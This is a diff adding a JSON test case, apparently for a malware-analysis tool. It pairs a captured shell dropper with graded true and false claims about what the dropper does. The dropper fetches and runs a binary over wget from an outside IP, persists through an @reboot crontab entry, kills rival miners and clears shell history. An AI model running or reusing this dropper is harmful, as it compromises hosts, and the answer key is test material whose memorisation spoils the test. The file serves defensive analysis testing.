@@ -1,0 +1,12 @@
+{
+ "name": "Shell dropper captured by the honeypot (script lines)",
+ "about": "Script evidence comes from LanPulse's own static analysis of the file, so this case also replays honeyanalysis.",
+ "script": "#!/bin/sh\ncd /tmp || cd /var/run\nwget http://198.51.100.23/bins/x86 -O .x; chmod 777 .x; ./.x\n(crontab -l; echo '@reboot /tmp/.x') | crontab -\npkill -9 xmrig; pkill -9 kdevtmpfsi\nhistory -c\n",
+ "claims": [
+   {"truth": true, "text": "It downloads a second-stage binary with wget from 198.51.100.23.", "kind": "capability", "confidence": "confirmed", "evidence": ["line:3"]},
+   {"truth": true, "text": "It persists with an @reboot crontab entry.", "kind": "persistence", "confidence": "confirmed", "evidence": ["line:4"]},
+   {"truth": true, "text": "It kills competing miners (xmrig, kdevtmpfsi) with pkill.", "kind": "competitor_killing", "confidence": "likely", "evidence": ["line:5"], "expect_any": true},
+   {"truth": false, "why": "no flood code", "text": "It launches DDoS floods.", "kind": "capability", "confidence": "likely", "evidence": ["line:3"]},
+   {"truth": false, "why": "nothing reads credentials", "text": "It harvests passwords from /etc/shadow.", "kind": "capability", "confidence": "likely", "evidence": ["line:6"]},
+   {"truth": false, "why": "invented line", "text": "It opens a reverse shell to 198.51.100.23:4444.", "kind": "c2", "confidence": "confirmed", "evidence": ["line:40"]}]
+}
